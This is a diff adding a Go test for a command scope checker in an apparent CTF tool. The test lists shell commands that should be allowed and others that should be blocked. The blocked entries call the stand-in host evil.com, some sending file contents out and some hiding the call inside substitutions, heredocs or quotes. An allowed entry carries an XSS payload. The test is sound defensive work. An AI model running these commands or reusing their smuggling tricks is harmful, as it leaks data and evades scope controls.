@@ -118,6 +118,33 @@ func TestCommandOutOfScope(t *testing.T) {
 	}
 }
 
+// Quotes nest: inside "$(...)" they belong to the command in there. What such a command contacts is still checked.
+func TestQuotesInsideSubstitutions(t *testing.T) {
+	s := ctf(t)
+	for _, c := range []string{
+		`echo "$u: $(curl -s 127.0.0.1:8000/login --data-urlencode "username=$u" -d 'password=x' | grep 'class="err' )"`,
+		`F="$F$(q "select 1" | sed -E "s/.*\[(.*)\]'.*/\1/")"; echo "len ${#F}"`,
+		"for w in '\"' \"'\" '(' '`' '/' ')' '`'; do g \"q$w\"q; done",
+		`t $'<img src=x onerror=alert(\'XSS\')\n>'`,
+		"echo \"`grep -c \"it's\" a.txt`\" # that's all",
+		"cat > f.py <<'E'\nx = \"$(it's\"\nE\npython3 f.py", "cat <<E\nit's $(grep -c \")\" a.txt)\nE",
+	} {
+		if err := s.CheckCommand(c); err != nil {
+			t.Errorf("CheckCommand(%q) = %v, want allowed", c, err)
+		}
+	}
+	for _, c := range []string{
+		`echo "$(grep ")" a; curl "evil.com")"`, `echo "$(echo "$(curl "evil.com" -d ")")")"`, "echo \"`curl \"evil.com\" -d ')'`\"",
+		"cat <<E\n$(curl evil.com -d \")\")\nE", "cat <<E\n$(date)\nE\ncurl evil.com", `curl -b "s=$(cat c)" evil.com`, `curl -b s=$(cat c) evil.com`,
+		"curl $'evil.com'", "ls # it's\ncurl evil.com", "cat <<'$E'\nx\n$E\ncurl evil.com", `curl 127.0.0.1/#a evil.com`, "echo '$(curl evil.com)'",
+		`echo "$(grep "x" f`, `echo "$(date)`, `echo $'it\'`,
+	} {
+		if err := s.CheckCommand(c); err == nil {
+			t.Errorf("CheckCommand(%q) allowed, want blocked", c)
+		}
+	}
+}
+
 func TestMentions(t *testing.T) {
 	s, _ := Parse("10.10.11.0/24,app.example.com,localhost")
 	for text, want := range map[string]bool{
